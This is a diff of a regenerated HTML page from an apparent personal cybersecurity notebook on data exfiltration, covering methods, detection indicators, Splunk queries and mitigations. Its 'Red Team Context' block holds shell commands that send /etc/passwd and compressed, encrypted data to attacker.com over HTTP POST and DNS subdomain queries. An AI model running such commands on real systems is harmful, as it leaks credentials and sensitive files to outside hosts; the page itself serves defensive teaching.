@@ -3,7 +3,7 @@
 "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd">
 <html xmlns="http://www.w3.org/1999/xhtml" lang="en" xml:lang="en">
 <head>
-<!-- 2026-08-07 Fri 15:44 -->
+<!-- 2026-12-01 Tue 21:27 -->
 <meta http-equiv="Content-Type" content="text/html;charset=utf-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1" />
 <title>Data Exfiltration</title>
@@ -868,18 +868,18 @@ pre {
 <h2>Table of Contents</h2>
 <div id="text-table-of-contents" role="doc-toc">
 <ul>
-<li><a href="#org115e623">Methods</a></li>
-<li><a href="#orgb605578">Red Team Context</a></li>
-<li><a href="#org6887128">Detection</a>
+<li><a href="#org61e68e4">Methods</a></li>
+<li><a href="#org2a29c01">Red Team Context</a></li>
+<li><a href="#orgb2327d6">Detection</a>
 <ul>
-<li><a href="#org721aedb">Volume-based</a></li>
-<li><a href="#orgc149bff">Protocol-based</a></li>
-<li><a href="#orgb0766fa">DLP Detection</a></li>
-<li><a href="#org8fcddce">Splunk / SIEM</a></li>
+<li><a href="#org3f9ff60">Volume-based</a></li>
+<li><a href="#org404c862">Protocol-based</a></li>
+<li><a href="#orga80314d">DLP Detection</a></li>
+<li><a href="#orgb601c70">Splunk / SIEM</a></li>
 </ul>
 </li>
-<li><a href="#org6145ba9">Mitigations</a></li>
-<li><a href="#orgeed16e6">Tips</a></li>
+<li><a href="#org1b15c15">Mitigations</a></li>
+<li><a href="#orgf4f175d">Tips</a></li>
 </ul>
 </div>
 </div>
@@ -899,9 +899,9 @@ Related: <a href="20260206T060457--data-breach__concept_cybersecurity.html">Data
          <a href="20260314T003332--command-and-control-server__concept_cybersecurity.html">Command and Control Server</a>
          <a href="20260206T060454--botnet__concept_cybersecurity.html">Botnet</a>
 </p>
-<div id="outline-container-org115e623" class="outline-2">
-<h2 id="org115e623">Methods</h2>
-<div class="outline-text-2" id="text-org115e623">
+<div id="outline-container-org61e68e4" class="outline-2">
+<h2 id="org61e68e4">Methods</h2>
+<div class="outline-text-2" id="text-org61e68e4">
 <table border="2" cellspacing="0" cellpadding="6" rules="groups" frame="hsides">
 
 
@@ -971,24 +971,24 @@ Related: <a href="20260206T060457--data-breach__concept_cybersecurity.html">Data
 </table>
 </div>
 </div>
-<div id="outline-container-orgb605578" class="outline-2">
-<h2 id="orgb605578">Red Team Context</h2>
-<div class="outline-text-2" id="text-orgb605578">
+<div id="outline-container-org2a29c01" class="outline-2">
+<h2 id="org2a29c01">Red Team Context</h2>
+<div class="outline-text-2" id="text-org2a29c01">
 <p>
 Post-exploitation, exfiltration is typically done carefully to
 avoid triggering DLP or anomaly detection:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_63c2f0371474417caf670d53d278a4a3>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_18a26d8d34b940488ddcef80493e2cef>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_63c2f0371474417caf670d53d278a4a3=document.querySelector('button[name=btn_63c2f0371474417caf670d53d278a4a3]');
-copyBtnbtn_63c2f0371474417caf670d53d278a4a3.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# HTTP exfiltration (blends with normal web traffic)\ncurl -X POST https://attacker.com/receive \\\n  -F \"data=@/etc/passwd\"\n\n# DNS exfiltration (bypasses HTTP inspection)\n# Encode data as subdomain — dnscat2, iodine\ncat /etc/passwd | base64 | while read chunk; do\n    dig ${chunk}.attacker.com\ndone\n\n# HTTPS to legitimate cloud (bypasses domain blocklists)\n# Upload to S3 bucket, Dropbox, or GitHub controlled by attacker\n\n# Compress and encrypt before exfil to reduce size and evade DLP\ntar czf - /sensitive/data | openssl enc -aes-256-cbc -k password \\\n  | curl -X POST https://attacker.com/ --data-binary @-\n`);copyBtnbtn_63c2f0371474417caf670d53d278a4a3.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_63c2f0371474417caf670d53d278a4a3.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_18a26d8d34b940488ddcef80493e2cef=document.querySelector('button[name=btn_18a26d8d34b940488ddcef80493e2cef]');
+copyBtnbtn_18a26d8d34b940488ddcef80493e2cef.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# HTTP exfiltration (blends with normal web traffic)\ncurl -X POST https://attacker.com/receive \\\n  -F \"data=@/etc/passwd\"\n\n# DNS exfiltration (bypasses HTTP inspection)\n# Encode data as subdomain — dnscat2, iodine\ncat /etc/passwd | base64 | while read chunk; do\n    dig ${chunk}.attacker.com\ndone\n\n# HTTPS to legitimate cloud (bypasses domain blocklists)\n# Upload to S3 bucket, Dropbox, or GitHub controlled by attacker\n\n# Compress and encrypt before exfil to reduce size and evade DLP\ntar czf - /sensitive/data | openssl enc -aes-256-cbc -k password \\\n  | curl -X POST https://attacker.com/ --data-binary @-\n`);copyBtnbtn_18a26d8d34b940488ddcef80493e2cef.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_18a26d8d34b940488ddcef80493e2cef.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">HTTP exfiltration (blends with normal web traffic)
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">HTTP exfiltration (blends with normal web traffic)
 </span>curl -X POST https://attacker.com/receive <span style="color: #2fafff;">\</span>
   -F <span style="color: var(--clr-string); background-color: var(--bg-string);">"data=@/etc/passwd"</span>
 
@@ -1004,7 +1004,7 @@ let res = copyTextToClipboard(`# HTTP exfiltration (blends with normal web traff
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Compress and encrypt before exfil to reduce size and evade DLP
 </span>tar czf - /sensitive/data | openssl enc -aes-256-cbc -k password <span style="color: #2fafff;">\</span>
   | curl -X POST https://attacker.com/ --data-binary @-
-</pre>
+</code></pre>
 </div></div>
 
 <p>
@@ -1012,83 +1012,83 @@ See <a href="20260214T085940--post-exploitation__concept_cybersecurity.html">Pos
 </p>
 </div>
 </div>
-<div id="outline-container-org6887128" class="outline-2">
-<h2 id="org6887128">Detection</h2>
-<div class="outline-text-2" id="text-org6887128">
+<div id="outline-container-orgb2327d6" class="outline-2">
+<h2 id="orgb2327d6">Detection</h2>
+<div class="outline-text-2" id="text-orgb2327d6">
 </div>
-<div id="outline-container-org721aedb" class="outline-3">
-<h3 id="org721aedb">Volume-based</h3>
-<div class="outline-text-3" id="text-org721aedb">
+<div id="outline-container-org3f9ff60" class="outline-3">
+<h3 id="org3f9ff60">Volume-based</h3>
+<div class="outline-text-3" id="text-org3f9ff60">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>TEXT</span><button class='copyBtn' name=btn_45a2032325a24ca9a472331d0123d2ef>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>TEXT</span><button class='copyBtn' name=btn_362a544c31e343769c54e2de9494ebe5>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_45a2032325a24ca9a472331d0123d2ef=document.querySelector('button[name=btn_45a2032325a24ca9a472331d0123d2ef]');
-copyBtnbtn_45a2032325a24ca9a472331d0123d2ef.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`— Unusually large outbound transfers from a single host\n— Data transferred at unusual times (off-hours)\n— Sustained high bandwidth to a single external IP\n`);copyBtnbtn_45a2032325a24ca9a472331d0123d2ef.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_45a2032325a24ca9a472331d0123d2ef.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_362a544c31e343769c54e2de9494ebe5=document.querySelector('button[name=btn_362a544c31e343769c54e2de9494ebe5]');
+copyBtnbtn_362a544c31e343769c54e2de9494ebe5.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`— Unusually large outbound transfers from a single host\n— Data transferred at unusual times (off-hours)\n— Sustained high bandwidth to a single external IP\n`);copyBtnbtn_362a544c31e343769c54e2de9494ebe5.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_362a544c31e343769c54e2de9494ebe5.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-text">&#8212; Unusually large outbound transfers from a single host
+<pre class="src src-text"><code>&#8212; Unusually large outbound transfers from a single host
 &#8212; Data transferred at unusual times (off-hours)
 &#8212; Sustained high bandwidth to a single external IP
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgc149bff" class="outline-3">
-<h3 id="orgc149bff">Protocol-based</h3>
-<div class="outline-text-3" id="text-orgc149bff">
+<div id="outline-container-org404c862" class="outline-3">
+<h3 id="org404c862">Protocol-based</h3>
+<div class="outline-text-3" id="text-org404c862">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>TEXT</span><button class='copyBtn' name=btn_d4fe3cf5fdd547af8fbe92813f102bb4>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>TEXT</span><button class='copyBtn' name=btn_43883d0ffd19484bb4d6e7c2017a6275>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_d4fe3cf5fdd547af8fbe92813f102bb4=document.querySelector('button[name=btn_d4fe3cf5fdd547af8fbe92813f102bb4]');
-copyBtnbtn_d4fe3cf5fdd547af8fbe92813f102bb4.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`— DNS: high query rate, long subdomain labels, NXDOMAIN flood\n— ICMP: oversized ping payloads, high frequency\n— HTTP: large POST bodies to unknown destinations\n— Encrypted traffic to non-standard ports\n`);copyBtnbtn_d4fe3cf5fdd547af8fbe92813f102bb4.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_d4fe3cf5fdd547af8fbe92813f102bb4.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_43883d0ffd19484bb4d6e7c2017a6275=document.querySelector('button[name=btn_43883d0ffd19484bb4d6e7c2017a6275]');
+copyBtnbtn_43883d0ffd19484bb4d6e7c2017a6275.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`— DNS: high query rate, long subdomain labels, NXDOMAIN flood\n— ICMP: oversized ping payloads, high frequency\n— HTTP: large POST bodies to unknown destinations\n— Encrypted traffic to non-standard ports\n`);copyBtnbtn_43883d0ffd19484bb4d6e7c2017a6275.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_43883d0ffd19484bb4d6e7c2017a6275.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-text">&#8212; DNS: high query rate, long subdomain labels, NXDOMAIN flood
+<pre class="src src-text"><code>&#8212; DNS: high query rate, long subdomain labels, NXDOMAIN flood
 &#8212; ICMP: oversized ping payloads, high frequency
 &#8212; HTTP: large POST bodies to unknown destinations
 &#8212; Encrypted traffic to non-standard ports
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgb0766fa" class="outline-3">
-<h3 id="orgb0766fa">DLP Detection</h3>
-<div class="outline-text-3" id="text-orgb0766fa">
+<div id="outline-container-orga80314d" class="outline-3">
+<h3 id="orga80314d">DLP Detection</h3>
+<div class="outline-text-3" id="text-orga80314d">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>TEXT</span><button class='copyBtn' name=btn_379f760463554e70bede99e3e4fdd810>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>TEXT</span><button class='copyBtn' name=btn_dabb26f2478e4abf82b46dfca480ece6>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_379f760463554e70bede99e3e4fdd810=document.querySelector('button[name=btn_379f760463554e70bede99e3e4fdd810]');
-copyBtnbtn_379f760463554e70bede99e3e4fdd810.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`— Content inspection: PII, financial data, credential patterns\n  in outbound HTTP/email\n— Block upload to unapproved cloud storage\n— Alert on large volume transfers to external destinations\n— USB write detection on endpoints\n`);copyBtnbtn_379f760463554e70bede99e3e4fdd810.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_379f760463554e70bede99e3e4fdd810.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_dabb26f2478e4abf82b46dfca480ece6=document.querySelector('button[name=btn_dabb26f2478e4abf82b46dfca480ece6]');
+copyBtnbtn_dabb26f2478e4abf82b46dfca480ece6.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`— Content inspection: PII, financial data, credential patterns\n  in outbound HTTP/email\n— Block upload to unapproved cloud storage\n— Alert on large volume transfers to external destinations\n— USB write detection on endpoints\n`);copyBtnbtn_dabb26f2478e4abf82b46dfca480ece6.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_dabb26f2478e4abf82b46dfca480ece6.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-text">&#8212; Content inspection: PII, financial data, credential patterns
+<pre class="src src-text"><code>&#8212; Content inspection: PII, financial data, credential patterns
   in outbound HTTP/email
 &#8212; Block upload to unapproved cloud storage
 &#8212; Alert on large volume transfers to external destinations
 &#8212; USB write detection on endpoints
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org8fcddce" class="outline-3">
-<h3 id="org8fcddce">Splunk / SIEM</h3>
-<div class="outline-text-3" id="text-org8fcddce">
+<div id="outline-container-orgb601c70" class="outline-3">
+<h3 id="orgb601c70">Splunk / SIEM</h3>
+<div class="outline-text-3" id="text-orgb601c70">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SPLUNK</span><button class='copyBtn' name=btn_1c9c86047a204daca06c037a6e5bbff3>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SPLUNK</span><button class='copyBtn' name=btn_56cc559a70a94a91ad954f775c6a058b>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_1c9c86047a204daca06c037a6e5bbff3=document.querySelector('button[name=btn_1c9c86047a204daca06c037a6e5bbff3]');
-copyBtnbtn_1c9c86047a204daca06c037a6e5bbff3.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`| Large outbound transfers\nindex=network\n| stats sum(bytes_out) as total_bytes by src_ip, dest_ip\n| where total_bytes > 100000000\n| sort -total_bytes\n\n| DNS query anomaly (potential tunnelling)\nindex=dns\n| stats count, avg(query_length) as avg_len by src_ip\n| where count > 500 OR avg_len > 50\n`);copyBtnbtn_1c9c86047a204daca06c037a6e5bbff3.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_1c9c86047a204daca06c037a6e5bbff3.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_56cc559a70a94a91ad954f775c6a058b=document.querySelector('button[name=btn_56cc559a70a94a91ad954f775c6a058b]');
+copyBtnbtn_56cc559a70a94a91ad954f775c6a058b.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`| Large outbound transfers\nindex=network\n| stats sum(bytes_out) as total_bytes by src_ip, dest_ip\n| where total_bytes > 100000000\n| sort -total_bytes\n\n| DNS query anomaly (potential tunnelling)\nindex=dns\n| stats count, avg(query_length) as avg_len by src_ip\n| where count > 500 OR avg_len > 50\n`);copyBtnbtn_56cc559a70a94a91ad954f775c6a058b.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_56cc559a70a94a91ad954f775c6a058b.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-splunk">| Large outbound transfers
+<pre class="src src-splunk"><code>| Large outbound transfers
 index=network
 | stats sum(bytes_out) as total_bytes by src_ip, dest_ip
 | where total_bytes &gt; 100000000
@@ -1098,14 +1098,14 @@ index=network
 index=dns
 | stats count, avg(query_length) as avg_len by src_ip
 | where count &gt; 500 OR avg_len &gt; 50
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
 </div>
-<div id="outline-container-org6145ba9" class="outline-2">
-<h2 id="org6145ba9">Mitigations</h2>
-<div class="outline-text-2" id="text-org6145ba9">
+<div id="outline-container-org1b15c15" class="outline-2">
+<h2 id="org1b15c15">Mitigations</h2>
+<div class="outline-text-2" id="text-org1b15c15">
 <table border="2" cellspacing="0" cellpadding="6" rules="groups" frame="hsides">
 
 
@@ -1159,9 +1159,9 @@ index=dns
 </table>
 </div>
 </div>
-<div id="outline-container-orgeed16e6" class="outline-2">
-<h2 id="orgeed16e6">Tips</h2>
-<div class="outline-text-2" id="text-orgeed16e6">
+<div id="outline-container-orgf4f175d" class="outline-2">
+<h2 id="orgf4f175d">Tips</h2>
+<div class="outline-text-2" id="text-orgf4f175d">
 <ul class="org-ul">
 <li>DNS is the most overlooked exfiltration channel — it is rarely
 blocked and often uninspected; ensure DNS queries are logged
